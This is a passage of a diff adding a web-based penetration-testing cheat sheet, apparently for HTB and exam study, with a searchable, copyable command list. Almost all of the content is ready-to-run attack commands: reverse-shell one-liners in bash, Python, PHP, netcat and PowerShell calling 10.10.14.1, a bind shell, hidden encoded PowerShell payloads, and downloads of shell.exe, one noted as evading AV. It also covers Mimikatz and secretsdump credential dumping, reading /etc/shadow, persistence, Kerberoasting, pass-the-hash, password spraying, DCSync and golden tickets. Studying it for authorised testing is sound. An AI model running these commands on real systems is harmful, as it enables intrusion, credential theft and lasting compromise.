+                  cmd: "socat TCP-LISTEN:4444 EXEC:'/bin/bash',pty,stderr,setsid,sigint,sane",
+                  note: "socat stable shell listener",
+                },
+              ],
+            },
+            {
+              title: "manual Windows exploitation",
+              cmds: [
+                {
+                  cmd: "python3 exploit.py 10.10.10.1 4444",
+                  note: "run public exploit directly — most ExploitDB scripts work this way",
+                },
+                {
+                  cmd: "python3 42315.py",
+                  note: "EternalBlue manual — github.com/helviojunior/MS17-010",
+                },
+                {
+                  cmd: "impacket-psexec administrator:password@10.10.10.1 cmd.exe",
+                  note: "PSExec via Impacket — no MSF needed",
+                },
+                {
+                  cmd: "impacket-smbexec domain/user:pass@10.10.10.1",
+                  note: "SMBExec — quieter than PSExec",
+                },
+                {
+                  cmd: "impacket-wmiexec domain/user:pass@10.10.10.1",
+                  note: "WMIExec — fileless execution",
+                },
+              ],
+            },
+            {
+              title: "manual credential dumping",
+              cmds: [
+                {
+                  cmd: ".\\mimikatz.exe privilege::debug sekurlsa::logonpasswords exit",
+                  note: "Mimikatz one-liner — dump creds",
+                },
+                {
+                  cmd: ".\\mimikatz.exe privilege::debug lsadump::sam exit",
+                  note: "dump SAM database",
+                },
+                {
+                  cmd: "reg save HKLM\\SAM sam.hive && reg save HKLM\\SYSTEM sys.hive",
+                  note: "save registry hives for offline cracking",
+                },
+                {
+                  cmd: "python3 secretsdump.py -sam sam.hive -system sys.hive LOCAL",
+                  note: "extract hashes from saved hives",
+                },
+                {
+                  cmd: "cat /etc/shadow",
+                  note: "Linux shadow file — needs root",
+                },
+                {
+                  cmd: "unshadow /etc/passwd /etc/shadow > hashes.txt && john hashes.txt",
+                  note: "unshadow + crack Linux hashes",
+                },
+              ],
+            },
+            {
+              title: "manual Windows persistence",
+              cmds: [
+                {
+                  cmd: "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v shell /t REG_SZ /d C:\\temp\\shell.exe",
+                  note: "registry run key persistence",
+                },
+                {
+                  cmd: 'schtasks /create /sc onlogon /tn "update" /tr C:\\temp\\shell.exe /ru SYSTEM',
+                  note: "scheduled task persistence",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "22",
+          title: "Active Directory enumeration",
+          phase: "phase3",
+          sections: [
+            {
+              title: "built-in commands",
+              cmds: [
+                { cmd: "net user /domain", note: "all domain users" },
+                {
+                  cmd: 'net group "Domain Admins" /domain',
+                  note: "domain admin members",
+                },
+                {
+                  cmd: 'net group "Enterprise Admins" /domain',
+                  note: "enterprise admin members",
+                },
+                {
+                  cmd: "nltest /dclist:domain.local",
+                  note: "list domain controllers",
+                },
+                {
+                  cmd: "setspn -T domain.local -Q */*",
+                  note: "find SPNs (Kerberoasting targets)",
+                },
+              ],
+            },
+            {
+              title: "PowerView",
+              cmds: [
+                {
+                  cmd: "Import-Module .\\PowerView.ps1",
+                  note: "load PowerView",
+                },
+                { cmd: "Get-NetDomain", note: "domain info" },
+                {
+                  cmd: "Get-NetUser | select samaccountname,description",
+                  note: "users + descriptions — look for passwords in description",
+                },
+                {
+                  cmd: 'Get-NetGroup -GroupName "Domain Admins" -FullData',
+                  note: "DA group members",
+                },
+                {
+                  cmd: "Find-LocalAdminAccess",
+                  note: "machines where current user is local admin",
+                },
+                {
+                  cmd: "Get-NetComputer | select dnshostname,operatingsystem",
+                  note: "all domain computers",
+                },
+                {
+                  cmd: "Invoke-ShareFinder",
+                  note: "find readable shares across domain",
+                },
+              ],
+            },
+            {
+              title: "BloodHound collection",
+              cmds: [
+                {
+                  cmd: "SharpHound.exe -c All --ZipFileName loot.zip",
+                  note: "collect all AD data and zip",
+                },
+                {
+                  cmd: "python3 bloodhound-python -d domain.local -u user -p pass -ns 10.10.10.1 -c All",
+                  note: "Python collector from Linux",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "23",
+          title: "Attacking AD authentication",
+          phase: "phase3",
+          sections: [
+            {
+              title: "Kerberoasting",
+              cmds: [
+                {
+                  cmd: "Invoke-Kerberoast -OutputFormat Hashcat | Select-Object Hash | Out-File hashes.txt",
+                  note: "PowerView — request TGS for all SPNs",
+                },
+                {
+                  cmd: "python3 GetUserSPNs.py domain.local/user:pass -dc-ip 10.10.10.1 -request",
+                  note: "Impacket from Linux",
+                },
+                {
+                  cmd: "hashcat -m 13100 hashes.txt rockyou.txt",
+                  note: "crack TGS tickets (-m 13100)",
+                },
+              ],
+            },
+            {
+              title: "AS-REP roasting",
+              cmds: [
+                {
+                  cmd: "python3 GetNPUsers.py domain.local/ -usersfile users.txt -dc-ip 10.10.10.1 -no-pass",
+                  note: "find users with pre-auth disabled",
+                },
+                {
+                  cmd: "hashcat -m 18200 asrep.txt rockyou.txt",
+                  note: "crack AS-REP hashes (-m 18200)",
+                },
+              ],
+            },
+            {
+              title: "pass the hash",
+              cmds: [
+                {
+                  cmd: "python3 psexec.py domain.local/admin@10.10.10.1 -hashes :NTLMHASH",
+                  note: "PTH with Impacket psexec",
+                },
+                {
+                  cmd: "evil-winrm -i 10.10.10.1 -u admin -H NTLMHASH",
+                  note: "PTH via WinRM",
+                },
+                {
+                  cmd: "crackmapexec smb 10.10.10.0/24 -u admin -H NTLMHASH",
+                  note: "spray hash across subnet",
+                },
+              ],
+            },
+            {
+              title: "password spraying",
+              cmds: [
+                {
+                  cmd: "crackmapexec smb 10.10.10.1 -u users.txt -p 'Password1' --continue-on-success",
+                  note: "spray one password — watch lockout threshold",
+                },
+                {
+                  cmd: "kerbrute passwordspray -d domain.local users.txt 'Password1'",
+                  note: "Kerberos spray — quieter, avoids some logs",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "24",
+          title: "Lateral movement in AD",
+          phase: "phase3",
+          sections: [
+            {
+              title: "credential dumping",
+              cmds: [
+                {
+                  cmd: "sekurlsa::logonpasswords",
+                  note: "Mimikatz — cleartext + hashes from LSASS",
+                },
+                { cmd: "lsadump::sam", note: "Mimikatz — dump SAM database" },
+                {
+                  cmd: "lsadump::dcsync /user:domain\\krbtgt",
+                  note: "DCSync — request krbtgt hash (needs DA)",
+                },
+                {
+                  cmd: "python3 secretsdump.py domain.local/admin@10.10.10.1 -hashes :HASH",
+                  note: "Impacket remote dump",
+                },
+              ],
+            },
+            {
+              title: "remote execution",
+              cmds: [
+                {
+                  cmd: "python3 psexec.py domain.local/admin:pass@10.10.10.2",
+                  note: "PSExec — noisy, drops binary",
+                },
+                {
+                  cmd: "python3 wmiexec.py domain.local/admin:pass@10.10.10.2",
+                  note: "WMI — quieter than PSExec",
+                },
+                {
+                  cmd: "evil-winrm -i 10.10.10.2 -u admin -p pass",
+                  note: "WinRM shell",
+                },
+                {
+                  cmd: "Enter-PSSession -ComputerName dc01 -Credential $cred",
+                  note: "PowerShell remoting",
+                },
+              ],
+            },
+            {
+              title: "golden / silver ticket",
+              cmds: [
+                {
+                  cmd: "kerberos::golden /user:Administrator /domain:domain.local /sid:S-1-5-21-... /krbtgt:HASH /ptt",
+                  note: "golden ticket — needs krbtgt hash",
+                },
+                {
+                  cmd: "kerberos::golden /user:Administrator /domain:domain.local /sid:S-1-5-21-... /target:dc01 /service:cifs /rc4:HASH /ptt",
+                  note: "silver ticket — specific service hash",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "rev",
+          title: "Reverse shells & listeners",
+          phase: "phase1",
+          sections: [
+            {
+              title: "listeners",
+              cmds: [
+                { cmd: "nc -lvnp 4444", note: "basic netcat listener" },
+                {
+                  cmd: "rlwrap nc -lvnp 4444",
+                  note: "with readline — arrow keys + history work",
+                },
+              ],
+            },
+            {
+              title: "Linux one-liners",
+              cmds: [
+                {
+                  cmd: "bash -i >& /dev/tcp/10.10.14.1/4444 0>&1",
+                  note: "bash reverse shell",
+                },
+                {
+                  cmd: 'python3 -c \'import socket,subprocess,os;s=socket.socket();s.connect(("10.10.14.1",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])\'',
+                  note: "Python3 reverse shell",
+                },
+                {
+                  cmd: 'php -r \'$sock=fsockopen("10.10.14.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");\'',
+                  note: "PHP reverse shell",
+                },
+                {
+                  cmd: "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.1 4444 >/tmp/f",
+                  note: "mkfifo netcat shell",
+                },
+              ],
+            },
+            {
+              title: "Windows one-liners",
+              cmds: [
+                {
+                  cmd: "powershell -nop -w hidden -c \"$c=New-Object Net.Sockets.TCPClient('10.10.14.1',4444);$s=$c.GetStream();$b=New-Object byte[] 1024;while(($n=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.UTF8Encoding).GetString($b,0,$n);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::UTF8).GetBytes($r);$s.Write($rb,0,$rb.Length)};$c.Close()\"",
+                  note: "PowerShell reverse shell — set LHOST and LPORT before use",
+                },
+                {
+                  cmd: "cmd.exe /c powershell -nop -ep bypass -w hidden -enc BASE64PAYLOAD",
+                  note: "run base64-encoded PS payload via cmd — useful in restricted environments",
+                },
+              ],
+            },
+            {
+              title: "shell upgrades",
+              cmds: [
+                {
+                  cmd: "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'",
+                  note: "step 1 — spawn PTY",
+                },
+                {
+                  cmd: "Ctrl+Z  then:  stty raw -echo  then:  fg  then:  export TERM=xterm",
+                  note: "step 2 — full interactive TTY",
+                },
+              ],
+            },
+          ],
+        },
+        {
+          num: "xfr",
+          title: "File transfers",
+          phase: "phase1",
+          sections: [
+            {
+              title: "serve files from attacker",
+              cmds: [
+                {
+                  cmd: "python3 -m http.server 8080",
+                  note: "HTTP server in current dir",
+                },
+                {
+                  cmd: "impacket-smbserver share . -smb2support",
+                  note: "SMB server — useful for Windows targets",
+                },
+              ],
+            },
+            {
+              title: "download on Linux target",
+              cmds: [
+                {
+                  cmd: "wget http://10.10.14.1:8080/file.elf -O /tmp/file.elf",
+                  note: "wget download",
+                },
+                {
+                  cmd: "curl http://10.10.14.1:8080/file.elf -o /tmp/file.elf",
+                  note: "curl download",
+                },
+              ],
+            },
+            {
+              title: "download on Windows target",
+              cmds: [
+                {
+                  cmd: "powershell -c \"(New-Object Net.WebClient).DownloadFile('http://10.10.14.1:8080/shell.exe','C:\\Windows\\Temp\\shell.exe')\"",
+                  note: "WebClient download",
+                },
+                {
+                  cmd: "certutil -urlcache -split -f http://10.10.14.1:8080/shell.exe C:\\Windows\\Temp\\shell.exe",
+                  note: "certutil — often missed by AV",
+                },
+                {
+                  cmd: "iwr -uri http://10.10.14.1:8080/shell.exe -outfile C:\\Windows\\Temp\\shell.exe",
+                  note: "Invoke-WebRequest shorthand",
+                },
+                {
+                  cmd: "copy \\\\10.10.14.1\\share\\shell.exe C:\\Windows\\Temp\\",
+                  note: "copy from SMB share",
+                },
+              ],
+            },
+          ],
+        },
+      ];
+
+      let currentPhase = "all";
+
+      function setPhase(p, btn) {
+        currentPhase = p;
+        document
+          .querySelectorAll(".phase-btn")
+          .forEach((b) => b.classList.remove("active"));
+        btn.classList.add("active");
+        filterAll();
+      }
+
+      function filterAll() {
+        const q = document.getElementById("search").value.toLowerCase();
+        render(q, currentPhase);
+      }
+
+      function copyCmd(btn, txt) {
+        navigator.clipboard
+          .writeText(txt)
+          .then(() => {
+            btn.textContent = "copied!";
+            btn.classList.add("copied");
+            setTimeout(() => {
+              btn.textContent = "copy";
+              btn.classList.remove("copied");
+            }, 1500);
+          })
+          .catch(() => {});
+      }
+
+      function toggleMod(id) {
+        const el = document.getElementById("body-" + id);
+        const chev = document.getElementById("chev-" + id);
+        el.classList.toggle("open");
+        if (chev) chev.classList.toggle("open");
+      }
+
+      function escHtml(s) {
+        return s
+          .replace(/&/g, "&amp;")
+          .replace(/</g, "&lt;")
+          .replace(/>/g, "&gt;")
+          .replace(/"/g, "&quot;");
+      }
+
+      function toggleCmd(id, btn) {
+        const el = document.getElementById(id);
+        if (el.classList.contains("collapsed")) {
+          el.classList.remove("collapsed");
+          btn.textContent = "▲ collapse";
+        } else {
+          el.classList.add("collapsed");
+          btn.textContent = "▼ show full command";
+        }
+      }
+
+      function render(q, phase) {
+        const list = document.getElementById("modules-list");
+        const nav = document.getElementById("nav-links");
+        let html = "";
+        let navHtml = "";
+        let cmdCount = 0;
+        let modCount = 0;
+
+        DATA.forEach((mod) => {
+          if (phase !== "all" && mod.phase !== phase) return;
+
+          let modHtml = "";
+          let hasMatch = false;
+
+          mod.sections.forEach((sec) => {
+            const filtered = sec.cmds.filter(
+              (c) =>
+                !q ||
+                c.cmd.toLowerCase().includes(q) ||
+                (c.note || "").toLowerCase().includes(q) ||
+                mod.title.toLowerCase().includes(q) ||
+                sec.title.toLowerCase().includes(q),
+            );
+            if (!filtered.length) return;
+            hasMatch = true;
+            cmdCount += filtered.length;
+
+            modHtml += `<div class="cmd-section">
+        <div class="cmd-section-title">${escHtml(sec.title)}</div>
+        <div class="cmd-list">
+          ${filtered
+            .map((c) => {
+              const long = c.cmd.length > 120;
+              const uid = "cmd" + Math.random().toString(36).slice(2, 8);
+              return `
+            <div class="cmd-item">
+              <div class="cmd-content">
+                <div class="cmd-code ${long ? "collapsed" : ""}" id="${uid}">${escHtml(c.cmd)}</div>
+                ${long ? `<button class="cmd-expand" onclick="toggleCmd('${uid}',this)">▼ show full command</button>` : ""}
+                ${c.note ? `<div class="cmd-note">${escHtml(c.note)}</div>` : ""}
+              </div>
+              <button class="copy-btn" onclick="copyCmd(this, ${JSON.stringify(c.cmd)})">copy</button>
+            </div>`;
+            })
+            .join("")}
+        </div>
+      </div>`;
+          });
+
+          if (!hasMatch) return;
+          modCount++;
+
+          const tagClass =
+            mod.phase === "phase1"
+              ? "tag-phase1"
+              : mod.phase === "phase2"
+                ? "tag-phase2"
+                : "tag-phase3";
+          const tagLabel =
+            mod.phase === "phase1"
+              ? "HTB Academy"
+              : mod.phase === "phase2"
+                ? "PG Practice"
+                : "Exam ready";
+          const id = mod.num.replace(/[^a-z0-9]/gi, "");
+
+          html += `<div class="mod-card" id="card-${id}">
+      <div class="mod-header" onclick="toggleMod('${id}')">
+        <span class="mod-num">${mod.num}</span>
+        <span class="mod-title">${escHtml(mod.title)}</span>
+        <span class="phase-tag ${tagClass}">${tagLabel}</span>
+        <i class="fa-solid fa-chevron-down chevron" id="chev-${id}"></i>
+      </div>
+      <div class="mod-body" id="body-${id}">${modHtml}</div>
+    </div>`;
+
+          navHtml += `<a class="nav-link" onclick="document.getElementById('card-${id}').scrollIntoView({behavior:'smooth'})">
+      <span class="nav-num">${mod.num}</span>
+      <span>${escHtml(mod.title)}</span>
+    </a>`;
+        });
+
+        if (!html) {
+          html = `<div class="empty-state"><i class="fa-solid fa-terminal"></i>no commands match "${escHtml(q)}"</div>`;
+        }
+
+        list.innerHTML = html;
+        nav.innerHTML = navHtml;
+        document.getElementById("total-cmds").textContent = cmdCount;
+        document.getElementById("total-mods").textContent = modCount;
+
+        if (q) {
+          DATA.forEach((mod) => {
+            const id = mod.num.replace(/[^a-z0-9]/gi, "");
+            const el = document.getElementById("body-" + id);
+            const chev = document.getElementById("chev-" + id);
+            if (el) {
+              el.classList.add("open");
+              if (chev) chev.classList.add("open");
+            }
+          });
+        }
+      }
+
+      render("", "all");
+    </script>
+  </body>
+</html>
